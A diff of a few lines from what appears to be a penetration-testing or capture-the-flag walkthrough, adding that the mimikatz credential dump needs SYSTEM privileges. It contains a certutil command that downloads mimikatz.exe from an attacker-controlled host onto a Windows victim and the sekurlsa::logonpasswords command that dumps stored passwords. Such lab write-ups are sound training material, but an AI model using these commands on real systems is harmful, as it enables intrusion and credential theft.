@@ -45,5 +45,5 @@ Now we can read the credentials file and extract the Administrator's password.
 ## Upload mimikatz to Windows victim and attack internally
 * Ref: https://www.varonis.com/blog/what-is-mimikatz/
 * Download mimikatz: `certutil.exe -urlcache -split -f http://10.10.14.14/mimikatz.exe mimikatz.exe`
-* Get saved password: `mimikatz # sekurlsa::logonpasswords`
+* Get saved password (MUST have SYSTEM): `mimikatz # sekurlsa::logonpasswords`
 
